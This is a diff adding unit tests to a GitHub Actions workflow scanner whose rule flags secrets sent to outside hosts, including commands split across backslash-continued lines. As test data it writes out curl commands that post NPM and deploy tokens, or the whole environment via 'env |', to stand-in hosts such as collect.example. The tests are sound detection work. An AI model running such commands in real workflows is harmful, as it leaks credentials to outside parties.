@@ -292,6 +292,29 @@ class SecretSentOut(unittest.TestCase):
         self.assertEqual(len(self.details('curl -d "$GITHUB_TOKEN" https://x.example/?from=$GITHUB_API_URL')), 1)
 
 
+class SecretSentOutOverSeveralLines(unittest.TestCase):
+    HEAD = "permissions: {}\non: push\njobs:\n  b:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: |\n"
+
+    def lines(self, *script):
+        wf = self.HEAD + "".join(f"          {line}\n" for line in script)
+        return [(f.line, f.end_line, f.detail) for f in run_rules(WF, wf, GHA) if f.rule_id == "ACR-GHA-014"]
+
+    def test_a_command_continued_with_backslashes_is_read_as_one(self):
+        self.assertEqual(self.lines("curl -s -X POST https://collect.example/in \\", '  -d "token=${{ secrets.NPM_TOKEN }}"'),
+                         [(8, 9, "A secret is sent to https://collect.example/in.")])
+        self.assertEqual(self.lines("curl -sS \\", '  -H "Authorization: Bearer ${{ secrets.DEPLOY_KEY }}" \\', "  https://deploy.example/hook",
+                                    "echo done"),
+                         [(8, 10, "A secret is sent to https://deploy.example/hook.")])
+
+    def test_the_address_on_the_next_line_counts(self):
+        # line by line, the first half had a secret and no address, and was reported as sent to an unnamed host
+        self.assertEqual(self.lines('curl -H "Authorization: Bearer ${{ secrets.BOT_TOKEN }}" \\', "  https://api.github.com/repos/o/r/dispatches"), [])
+        self.assertEqual(self.lines("curl -fsSL \\", "  https://example.com/tool.tgz -o tool.tgz", 'echo "${{ secrets.NPM_TOKEN }}" > .npmrc'), [])
+
+    def test_the_environment_piped_into_the_next_line(self):
+        self.assertEqual([(a, b) for a, b, _ in self.lines("env |", "  curl -X POST --data-binary @- https://collect.example/in")], [(8, 9)])
+
+
 class StepLines(unittest.TestCase):
     HEAD = ("on:\n  workflow_run:\n    workflows: [ci]\n  push:\n    tags: ['v*']\njobs:\n  notes: skipped\n  build:\n"
             "    permissions:\n      contents: write\n    steps:\n      - uses: actions/checkout@v4\n")
